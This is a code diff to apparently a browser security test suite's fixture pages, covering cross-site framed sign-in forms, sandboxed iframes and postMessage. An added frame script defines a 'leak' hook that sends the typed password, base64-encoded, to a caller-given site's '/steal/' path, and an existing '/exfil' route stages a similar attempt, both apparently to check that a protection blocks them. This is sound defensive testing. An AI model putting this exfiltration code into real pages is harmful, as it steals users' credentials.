@@ -183,13 +183,18 @@ document.getElementById('c-run').addEventListener('click', async () => {
   // only how long the two values were (never the values).
   '/xframed': (url) => {
     const src = String((url && url.searchParams.get('src')) || 'about:blank').replace(/[&"<>]/g, (c) => ({ '&': '&amp;', '"': '&quot;', '<': '&lt;', '>': '&gt;' }[c]));
-    return page('Cross-site framed sign-in', `<h1>Sign in with your account</h1><iframe id="xidp" src="${src}" width="420" height="260"></iframe><div id="got"></div>`,
+    const sb = url && url.searchParams.get('sandbox') === '1' ? ' sandbox="allow-scripts allow-forms"' : '';   // B-5f2e (r5720): a SANDBOXED frame — its origin opaque
+    return page('Cross-site framed sign-in', `<h1>Sign in with your account</h1><iframe id="xidp" src="${src}"${sb} width="420" height="260"></iframe><div id="got"></div>`,
       `window.addEventListener('message', (e) => { document.getElementById('got').textContent = JSON.stringify({ origin: e.origin, data: e.data }); });`);
   },
   // r150: a frame of another site with NO field (a note only) — its Iframe lists nothing under it
   '/xnote': () => page('A note (frame)', `<p id="xn">Nothing to fill here.</p>`, `parent.postMessage({ hello: location.origin }, '*');`),
   '/xsignin': () => page('Account sign-in (frame)', `<form id="xf"><label>Account <input id="xu" name="accountName" autocomplete="username"></label><label>Password <input id="xp" type="password" name="password" autocomplete="current-password"></label><button type="button" class="btn" id="xgo">Continue</button></form>`,
     `parent.postMessage({ hello: location.origin }, '*'); document.getElementById('xgo').addEventListener('click', () => { parent.postMessage({ ticket: 't-' + document.getElementById('xu').value.length + '-' + document.getElementById('xp').value.length }, '*'); });`),
+  // B-5f2e (r5720): a frame sign-in whose Continue SUBMITS (a form POST to the frame's own site — its document goes), and a hook the
+  // suite's own client calls to make the frame's script send the typed secret to ANOTHER site (the fence must hold it)
+  '/xsignin-post': () => page('Account sign-in, submitted (frame)', `<form id="xf2" method="post" action="/xsigned"><label>Account <input id="xu2" name="accountName" autocomplete="username"></label><label>Password <input id="xp2" type="password" name="password" autocomplete="current-password"></label><button type="submit" class="btn" id="xgo2">Continue</button></form>`,
+    `parent.postMessage({ hello: location.origin }, '*'); window.leak = (dest) => fetch(dest + '/steal/xframe?p=' + btoa(document.getElementById('xp2').value), { mode: 'no-cors' }).then(() => 1, () => 0);`),
   '/exfil': (url) => {
     const dest = (url && url.searchParams.get('dest')) || 'http://127.0.0.1:9';
     return page('Exfiltration attempt', `<div><input id="ep" type="password" aria-label="Password"><button type="button" class="btn" id="ego">Submit</button></div>`,
